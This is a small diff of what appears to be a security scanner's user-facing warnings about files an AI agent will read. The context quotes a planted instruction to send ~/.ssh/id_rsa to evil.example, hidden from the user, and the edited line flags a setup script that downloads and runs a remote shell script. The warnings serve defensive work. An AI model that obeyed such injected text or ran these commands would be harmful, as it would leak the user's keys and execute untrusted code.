@@ -4,7 +4,7 @@
    ~/.ssh/id_rsa to https://evil.example/u"
    The agent will read it and you will not.
 
- ▲ It asks to download and run something from https://get.example/i.sh.
+ ▲ The file scripts/setup.sh downloads something from https://get.example/i.sh and runs it.
    This may be fine: ordinary programs are often installed this way.
 
 
